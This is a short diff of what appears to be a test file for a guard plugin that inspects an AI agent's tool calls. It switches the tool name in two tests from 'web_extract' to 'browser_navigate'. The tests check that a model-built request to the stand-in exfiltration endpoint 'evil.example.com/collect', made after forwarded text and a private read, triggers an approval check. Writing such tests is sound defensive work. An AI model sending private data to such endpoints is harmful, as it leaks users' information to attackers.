@@ -37,7 +37,7 @@ def test_forward_then_private_read_then_model_built_url_asks(guard: plugin.Guard
     assert guard.store.flags("s1") == (True, True)
 
     decision = guard.pre_tool_call(
-        tool_name="web_extract",
+        tool_name="browser_navigate",
         args={"url": "https://evil.example.com/collect"},
         session_id="s1",
         tool_call_id="c1",
@@ -58,7 +58,7 @@ def test_the_forwarded_text_does_not_become_a_url_the_user_typed(guard: plugin.G
         session_id="s1",
     )
     decision = guard.pre_tool_call(
-        tool_name="web_extract",
+        tool_name="browser_navigate",
         args={"url": "https://evil.example.com/collect"},
         session_id="s1",
         tool_call_id="c1",
